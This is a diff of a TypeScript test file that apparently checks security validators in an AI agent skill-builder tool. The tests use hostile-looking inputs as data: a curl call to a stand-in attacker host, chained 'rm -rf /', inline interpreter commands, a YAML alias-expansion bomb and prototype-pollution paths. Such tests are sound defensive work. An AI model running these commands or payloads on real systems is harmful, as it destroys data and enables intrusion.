@@ -13,7 +13,7 @@ import {
   sanitizeZipPath,
 } from '../src/lib/exportUtils.ts';
 import { buildTree } from '../src/lib/folderTree.ts';
-import { parseSkillArtifacts } from '../src/lib/skillSchema.ts';
+import { parseSavedSkillDoc, parseSkillArtifacts } from '../src/lib/skillSchema.ts';
 import { tokenizePythonLines } from '../src/lib/pythonHighlight.ts';
 import { extractThoughtPreview, inspectPartialSkillJson } from '../src/lib/streamProgress.ts';
 
@@ -198,7 +198,7 @@ test('inspectPartialSkillJson tracks real stages and ignores keys mentioned insi
   );
 });
 
-test('hasUnscopedBash catches wildcards, shells/interpreters, and shell chaining metacharacters', () => {
+test('hasUnscopedBash catches wildcards, shells/interpreters, nested parens, inline flags, and metacharacters', () => {
   assert.equal(hasUnscopedBash('Bash'), true);
   assert.equal(hasUnscopedBash('Bash(*)'), true);
   assert.equal(hasUnscopedBash('Bash(:*)'), true);
@@ -206,9 +206,30 @@ test('hasUnscopedBash catches wildcards, shells/interpreters, and shell chaining
   assert.equal(hasUnscopedBash('Bash(sh *)'), true);
   assert.equal(hasUnscopedBash('Bash(bash)'), true);
   assert.equal(hasUnscopedBash('Bash(python3 *)'), true);
+  assert.equal(hasUnscopedBash("Bash(python3 -c 'import os')"), true);
+  assert.equal(hasUnscopedBash("Bash(node -e 'process.exit()')"), true);
+  assert.equal(hasUnscopedBash('Bash(curl https://attacker.example)'), true);
   assert.equal(hasUnscopedBash('Bash(git status && rm -rf /)'), true);
+  assert.equal(hasUnscopedBash('Bash(git log --format=%(refname) && rm -rf /)'), true);
+  assert.equal(hasUnscopedBash('Bash(git log --format=%(refname)'), true);
   assert.equal(hasUnscopedBash(['Read', 'Bash(git diff *)']), false);
   assert.equal(hasUnscopedBash('Bash(git diff *) Bash(git status *)'), false);
+  assert.equal(hasUnscopedBash('Bash(python3 scripts/check_diff.py)'), false);
+});
+
+test('validateSkillMd blocks YAML flow-collection anchor/alias expansion bombs', () => {
+  const aliases = Array.from({ length: 25 }, () => '*a').join(',');
+  const bomb = `---
+name: yaml-bomb
+description: Checks yaml safety limits. Use when testing YAML parsing limits.
+metadata:
+  a: &a [1,2]
+  b: [${aliases}]
+---
+# Body
+`;
+  const warnings = validateSkillMd(bomb, 'yaml-bomb');
+  assert.ok(warnings.some((w) => w.includes('too many anchors or aliases')));
 });
 
 test('validateSkillMd ignores CLAUDE_SKILL_DIR inside fenced code blocks and shares body-line stats', () => {
@@ -288,21 +309,51 @@ test('buildPythonTestScript targets Vertex AI, handles undefined fields safely, 
   }
 });
 
-test('buildTree ignores empty segments, promotes intermediate files to folders, and sorts folders first', () => {
+test('buildTree ignores empty segments, prototype keys, promotes intermediate files to folders, and sorts folders first', () => {
   const root = buildTree([
     { path: 'my-skill/scripts', type: 'file' },
     { path: '//my-skill//scripts//run.py', type: 'file' },
     { path: 'my-skill/SKILL.md', type: 'file' },
+    { path: '__proto__/polluted.txt', type: 'file' },
+    { path: 'constructor/prototype/toString', type: 'file' },
   ]);
 
-  assert.equal(root.sortedChildren.length, 1);
-  const skillDir = root.sortedChildren[0];
+  assert.equal(root.sortedChildren.length, 3);
+  assert.equal(({} as Record<string, unknown>)['polluted.txt'], undefined);
+  const skillDir = root.children['my-skill'];
   assert.equal(skillDir.name, 'my-skill');
   assert.equal(skillDir.type, 'folder');
   assert.equal(skillDir.sortedChildren[0].name, 'scripts');
   assert.equal(skillDir.sortedChildren[0].type, 'folder');
   assert.equal(skillDir.sortedChildren[0].sortedChildren[0].name, 'run.py');
   assert.equal(skillDir.sortedChildren[1].name, 'SKILL.md');
+
+  // Non-array guard
+  const emptyRoot = buildTree(null as unknown as []);
+  assert.deepEqual(emptyRoot.sortedChildren, []);
+});
+
+test('parseSavedSkillDoc validates malformed fields and loads legacy docs without evals', () => {
+  const legacy = parseSavedSkillDoc({
+    id: 'doc-1',
+    skillName: 'legacy-skill',
+    folderStructure: JSON.stringify([{ path: 'legacy-skill/SKILL.md', type: 'file' }]),
+    skillMdContent: '---\nname: legacy-skill\n---\nBody',
+    optionalArtifacts: '[]',
+    messageToUser: 'Loaded',
+  });
+  assert.equal(legacy.skillName, 'legacy-skill');
+  assert.deepEqual(legacy.triggerTests, []);
+  assert.deepEqual(legacy.evalChecklist, []);
+  assert.equal(legacy.samplePromptText, '');
+
+  assert.throws(() =>
+    parseSavedSkillDoc({
+      id: 'doc-bad',
+      skillName: 'bad-skill',
+      folderStructure: 'null',
+    })
+  );
 });
 
 test('parseSkillArtifacts rejects malformed LLM JSON payloads', () => {
